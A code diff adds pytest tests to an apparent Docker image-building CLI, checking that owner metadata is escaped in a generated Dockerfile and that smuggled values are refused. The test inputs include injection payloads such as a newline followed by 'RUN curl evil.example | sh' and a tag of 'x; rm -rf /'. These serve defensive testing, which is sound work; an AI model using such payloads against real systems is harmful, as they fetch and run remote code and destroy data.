@@ -121,6 +121,43 @@ def test_image_context(bundle, tmp_path, capsys):
     assert "cannot be packaged" in capsys.readouterr().err
 
 
+def _bundle_with(tmp_path, paths, capsys, **metadata):
+    data = yaml.safe_load(open(paths["spec"]))
+    data["metadata"].update(metadata)
+    spec = tmp_path / "s.yaml"
+    spec.write_text(yaml.safe_dump(data))
+    out = tmp_path / "b"
+    assert main(["build", str(spec), "--out", str(out)]) == 0
+    capsys.readouterr()
+    return out
+
+
+def test_free_text_cannot_break_or_extend_the_dockerfile(tmp_path, paths, capsys):
+    out = _bundle_with(tmp_path, paths, capsys, owner='Team "A" $HOME \\ end')
+    ctx = tmp_path / "ctx"
+    assert main(["image", str(out), "--out", str(ctx)]) == 0
+    capsys.readouterr()
+    dockerfile = (ctx / "Dockerfile").read_text()
+    assert 'org.opencontainers.image.vendor="Team \\"A\\" \\$HOME \\\\ end"' in dockerfile
+    # Still exactly the instructions the template has: nothing was added or cut short.
+    instructions = [line.split()[0] for line in dockerfile.splitlines() if line and not line.startswith(("#", " "))]
+    assert instructions == ["ARG", "FROM", "COPY", "ENV", "LABEL"]
+
+
+def test_line_break_in_owner_is_refused(tmp_path, paths, capsys):
+    out = _bundle_with(tmp_path, paths, capsys, owner="team\nRUN curl evil.example | sh")
+    ctx = tmp_path / "ctx"
+    assert main(["image", str(out), "--out", str(ctx)]) == 1
+    assert "control character in a value used as an image label" in capsys.readouterr().err
+    assert not ctx.exists()
+
+
+@pytest.mark.parametrize("flag, value", [("--runtime-image", "base:1\nRUN id"), ("--runtime-image", "base 1"), ("--tag", "x; rm -rf /")])
+def test_image_references_are_validated(bundle, tmp_path, capsys, flag, value):
+    assert main(["image", str(bundle), "--out", str(tmp_path / "ctx"), flag, value]) == 1
+    assert "is not a valid image reference" in capsys.readouterr().err
+
+
 def test_runtime_dockerfile(capsys):
     assert main(["runtime-dockerfile"]) == 0
     out = capsys.readouterr().out
